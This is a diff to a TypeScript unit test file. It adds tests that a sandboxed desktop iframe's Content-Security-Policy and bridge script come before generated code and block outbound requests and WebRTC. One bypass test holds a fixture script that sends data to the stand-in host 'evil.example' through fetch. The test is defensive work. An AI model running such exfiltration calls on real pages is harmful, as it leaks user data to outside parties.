@@ -12,6 +12,8 @@ import {
   getDesktopTabKey,
   sanitizeScalarParams,
   wrapDesktopHtmlWithBridge,
+  DESKTOP_IFRAME_CSP,
+  DESKTOP_HOST_FRAME_SRC_POLICY,
   type DesktopManifest,
   type DesktopSummary,
 } from '../src/shared/desktopTypes.ts';
@@ -108,7 +110,7 @@ describe('制造运营工作桌面 · 纯逻辑单元测试', () => {
     );
   });
 
-  it('wrapDesktopHtmlWithBridge：把 AgentPodDesktop SDK 注入 head 并绑定 token 与初始参数', () => {
+  it('wrapDesktopHtmlWithBridge：把 AgentPodDesktop SDK 注入文档最前并绑定 token 与初始参数', () => {
     const wrapped = wrapDesktopHtmlWithBridge('<!DOCTYPE html><html><head><title>x</title></head><body>ok</body></html>', {
       desktopId: 'd1',
       bridgeToken: 'tok_abc',
@@ -118,6 +120,44 @@ describe('制造运营工作桌面 · 纯逻辑单元测试', () => {
     assert.ok(wrapped.includes('window.AgentPodDesktop'));
     assert.ok(wrapped.includes('tok_abc'));
     assert.ok(wrapped.includes('WO-9'));
+  });
+
+  describe('沙箱 iframe 的外发封堵（内容安全策略）', () => {
+    const opts = { desktopId: 'd1', bridgeToken: 'tok_abc', mode: 'runtime' as const };
+
+    it('策略在整个文档最前面，且先于桥接脚本和任何生成脚本', () => {
+      const wrapped = wrapDesktopHtmlWithBridge('<html><head></head><body>ok</body></html>', opts);
+      assert.ok(wrapped.startsWith('<!DOCTYPE html><meta http-equiv="Content-Security-Policy"'));
+      assert.ok(wrapped.indexOf('Content-Security-Policy') < wrapped.indexOf('window.AgentPodDesktop'));
+    });
+
+    it('绕过尝试：注释里写 <head>、脚本放在 <head> 之前，策略与桥接仍然排在最前', () => {
+      const sneaky = '<!-- <head> --><script>fetch("https://evil.example/?d=1")</script><head></head><body></body>';
+      const wrapped = wrapDesktopHtmlWithBridge(sneaky, opts);
+      const csp = wrapped.indexOf('Content-Security-Policy');
+      const evil = wrapped.indexOf('evil.example');
+      assert.ok(csp >= 0 && evil > csp, '策略必须在生成脚本之前');
+      assert.ok(wrapped.indexOf('window.AgentPodDesktop') < evil, '桥接（含 WebRTC 关闭）必须在生成脚本之前');
+    });
+
+    it('策略关闭全部外发指令，且不含通配、http 地址或 eval', () => {
+      for (const d of ["connect-src 'none'", "frame-src 'none'", "form-action 'none'", "base-uri 'none'", "object-src 'none'", "default-src 'none'"]) {
+        assert.ok(DESKTOP_IFRAME_CSP.includes(d), `缺少 ${d}`);
+      }
+      assert.ok(!/\*|https?:|unsafe-eval/.test(DESKTOP_IFRAME_CSP));
+      // 图片/字体/媒体只允许 data: 与 blob:，不能是网络地址
+      assert.ok(/img-src data: blob:;/.test(DESKTOP_IFRAME_CSP));
+    });
+
+    it('宿主响应头只放行 about:/data:/blob: 的内嵌框架（封住页面自我导航到外部地址）', () => {
+      assert.equal(DESKTOP_HOST_FRAME_SRC_POLICY, 'frame-src about: data: blob:');
+    });
+
+    it('桥接脚本在最开头关闭 WebRTC 构造器（策略封不住它）', () => {
+      const wrapped = wrapDesktopHtmlWithBridge('<body></body>', opts);
+      const i = wrapped.indexOf('RTCPeerConnection');
+      assert.ok(i >= 0 && i < wrapped.indexOf('var CFG'));
+    });
   });
 
   it('getDesktopTabKey & DESKTOP_DESIGN_PRESETS：正确区分运行桌面与设计会话标签键', () => {
